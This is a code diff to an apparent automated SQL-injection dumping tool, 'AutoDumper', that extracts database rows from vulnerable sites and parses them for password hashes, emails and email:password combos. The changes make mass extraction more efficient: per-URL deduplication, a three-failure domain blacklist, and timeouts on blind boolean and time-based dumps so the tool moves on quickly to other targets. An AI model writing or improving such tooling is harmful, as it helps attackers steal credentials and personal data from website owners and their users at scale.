@@ -441,9 +441,11 @@ class AutoDumper:
         self.dump_dir = Path(getattr(config, 'dump_dir', 'dumps'))
         self.dump_dir.mkdir(parents=True, exist_ok=True)
         
-        # Track dumped domains to avoid re-dumping within the same session
-        self._dumped_domains: set = set()
-        self._failed_domains: set = set()  # Domains that returned 0 data
+        # Track dumped URLs to avoid re-dumping within the same session
+        self._dumped_urls: set = set()  # Full URLs already dumped
+        self._dumped_domains: set = set()  # Domains with at least one successful dump
+        self._failed_domain_count: dict = {}  # domain → failure count
+        self._FAIL_THRESHOLD = 3  # Blacklist domain after N failures
 
     # ──────────────────────────────────────────────────────────
     # Main orchestrator
@@ -522,12 +524,15 @@ class AutoDumper:
                 logger.info(f"[AutoDump] Skipping {url[:60]} — admin/CMS endpoint")
                 return parsed
             
-            # Deduplicate: skip domains already dumped or known to fail
-            if _domain in self._dumped_domains:
-                logger.info(f"[AutoDump] Skipping {_domain} — already dumped this session")
+            # Deduplicate: skip exact URLs already dumped
+            _url_key = url.split('?')[0] + '?' + sqli_result.parameter if hasattr(sqli_result, 'parameter') else url
+            if _url_key in self._dumped_urls:
+                logger.info(f"[AutoDump] Skipping {url[:60]} — same URL+param already dumped")
                 return parsed
-            if _domain in self._failed_domains:
-                logger.info(f"[AutoDump] Skipping {_domain} — previously failed")
+            # Skip domain only after repeated failures (not just one)
+            _fail_count = self._failed_domain_count.get(_domain, 0)
+            if _fail_count >= self._FAIL_THRESHOLD:
+                logger.info(f"[AutoDump] Skipping {_domain} — failed {_fail_count}x this session")
                 return parsed
         except Exception as e:
             logger.debug(f"checking failed domains: {e}")
@@ -565,11 +570,17 @@ class AutoDumper:
                     logger.debug(f"[AutoDump] Union dump failed: {e}")
         
         elif sqli_result.injection_type in ("boolean", "time"):
-            # Blind dumper
+            # Blind dumper — capped by blind_dump_timeout to prevent hours-long extractions
             if getattr(self.config, 'dumper_blind_enabled', True):
+                _bt = getattr(self.config, 'blind_dump_timeout', 90)
                 try:
-                    dump_data = await self.dumper.blind_targeted_dump(sqli_result, session)
+                    dump_data = await asyncio.wait_for(
+                        self.dumper.blind_targeted_dump(sqli_result, session),
+                        timeout=_bt,
+                    )
                     parsed.source = "blind"
+                except asyncio.TimeoutError:
+                    logger.info(f"[AutoDump] Blind dump timed out after {_bt}s for {url[:60]}")
                 except Exception as e:
                     logger.debug(f"[AutoDump] Blind dump failed: {e}")
         
@@ -600,9 +611,15 @@ class AutoDumper:
             
             # Blind fallback for error-based when direct extraction fails
             if not dump_data and getattr(self.config, 'dumper_blind_enabled', True):
+                _bt = getattr(self.config, 'blind_dump_timeout', 90)
                 try:
-                    dump_data = await self.dumper.blind_targeted_dump(sqli_result, session)
+                    dump_data = await asyncio.wait_for(
+                        self.dumper.blind_targeted_dump(sqli_result, session),
+                        timeout=_bt,
+                    )
                     parsed.source = "error_blind"
+                except asyncio.TimeoutError:
+                    logger.info(f"[AutoDump] Error-blind fallback timed out after {_bt}s")
                 except Exception as e:
                     logger.debug(f"[AutoDump] Error-blind fallback failed: {e}")
         
@@ -623,9 +640,15 @@ class AutoDumper:
             
             # Blind fallback
             if not dump_data and getattr(self.config, 'dumper_blind_enabled', True):
+                _bt = getattr(self.config, 'blind_dump_timeout', 90)
                 try:
-                    dump_data = await self.dumper.blind_targeted_dump(sqli_result, session)
+                    dump_data = await asyncio.wait_for(
+                        self.dumper.blind_targeted_dump(sqli_result, session),
+                        timeout=_bt,
+                    )
                     parsed.source = f"{sqli_result.injection_type}_blind"
+                except asyncio.TimeoutError:
+                    logger.info(f"[AutoDump] {sqli_result.injection_type} blind timed out after {_bt}s")
                 except Exception as e:
                     logger.debug(f"[AutoDump] {sqli_result.injection_type} blind fallback failed: {e}")
         
@@ -642,9 +665,15 @@ class AutoDumper:
                 logger.debug(f"[AutoDump] Generic error-based failed: {e}")
             
             if not dump_data and getattr(self.config, 'dumper_blind_enabled', True):
+                _bt = getattr(self.config, 'blind_dump_timeout', 90)
                 try:
-                    dump_data = await self.dumper.blind_targeted_dump(sqli_result, session)
+                    dump_data = await asyncio.wait_for(
+                        self.dumper.blind_targeted_dump(sqli_result, session),
+                        timeout=_bt,
+                    )
                     parsed.source = "generic_blind"
+                except asyncio.TimeoutError:
+                    logger.info(f"[AutoDump] Generic blind timed out after {_bt}s")
                 except Exception as e:
                     logger.debug(f"[AutoDump] Generic blind fallback failed: {e}")
         
@@ -663,13 +692,16 @@ class AutoDumper:
         
         if not dump_data or dump_data.total_rows == 0:
             logger.info(f"[AutoDump] No data extracted from {url[:60]}")
-            # Track failed domain to avoid re-attempting
+            # Increment failure counter for domain (blacklist after threshold)
             try:
                 from urllib.parse import urlparse as _urlparse2
                 _fd = _urlparse2(url).netloc.lower().split(":")[0]
-                self._failed_domains.add(_fd)
+                self._failed_domain_count[_fd] = self._failed_domain_count.get(_fd, 0) + 1
+                _fc = self._failed_domain_count[_fd]
+                if _fc >= self._FAIL_THRESHOLD:
+                    logger.info(f"[AutoDump] {_fd} hit {_fc} failures — blacklisted for session")
             except Exception as e:
-                logger.debug(f"adding to failed domains: {e}")
+                logger.debug(f"tracking failed domain counter: {e}")
             return parsed
         
         # ── Step 3: Deep-parse all dumped rows ──
@@ -807,11 +839,15 @@ class AutoDumper:
                     f"{len(parsed.hashes)} hashes, {len(parsed.emails)} emails, "
                     f"{len(parsed.combos_email_pass)} combos")
         
-        # Track successful domain
+        # Track successful dump — URL-level dedup + domain-level tracking
         try:
             from urllib.parse import urlparse as _urlparse3
             _sd = _urlparse3(url).netloc.lower().split(":")[0]
             self._dumped_domains.add(_sd)
+            _url_key = url.split('?')[0] + '?' + getattr(sqli_result, 'parameter', '')
+            self._dumped_urls.add(_url_key)
+            # Clear failure counter on success — domain works
+            self._failed_domain_count.pop(_sd, None)
         except Exception as e:
             logger.debug(f"adding to dumped domains: {e}")
         
